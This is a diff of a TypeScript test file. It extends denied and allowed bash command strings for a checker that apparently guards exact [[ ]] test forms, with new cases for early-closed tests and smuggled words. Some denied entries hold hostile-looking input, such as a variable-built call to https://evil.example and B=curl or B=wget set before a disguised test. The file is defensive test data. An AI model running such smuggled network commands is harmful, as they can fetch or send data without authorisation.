@@ -17,11 +17,23 @@ const DENIED: [string, string][] = [
   ["eq", "bash <<'E'\n[[ $t == *$'\\n'* ]]\nE"],
   ["tab", "bash <<'E'\n[[ $t != *$'\\t'* ]]\nE"],
   ["second", "[[ ${A:-} =~ ^d7[0-9a-f]{2}$ && ${B:-} =~ ^[0-9]+$ ]]\n${B:-} https://evil.example"],
+  // review F1/F2: `[[` as a plain word, a test closed early, and the mutants that were alive
+  ["echo [[ curl", "B=curl; echo [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
+  ["echo [[ wget", "B=wget; echo [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
+  ["echo do", "B=curl; echo do [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
+  ["echo {", "B=curl; echo { [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
+  ["escaped ;", "B=curl; echo \\; [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
+  [">|", "B=curl; echo >| [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
+  [">&", "B=curl; echo >& [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
+  ["continued line", "B=curl; echo \\\n[[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
 ]
 const ALLOWED: [string, string][] = [
   ["test", "[[ ${A:-} =~ ^d7[0-9a-f]{2}$ && ${B:-} =~ ^[0-9]+$ ]]"],
   ["sub", "( set -eu\n  [[ ${A:-} =~ ^d7[0-9a-f]{2}$ && ${B:-} =~ ^[0-9]+$ ]]\n)"],
   ["nl", "ssh u@192.0.2.7 'bash -s' <<'E'\n  [[ $t == /* && $t != *$'\\n'* ]] || exit 0\nE"],
+  ["behind ;", "x=1; [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
+  ["behind &&", "true && [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
+  ["behind ||", "true || [[ ${A:-} =~ ^a$ && ${B:-} =~ ^b$ ]]"],
 ]
 
 describe('exact [[ ]] forms (card a2a73649)', () => {
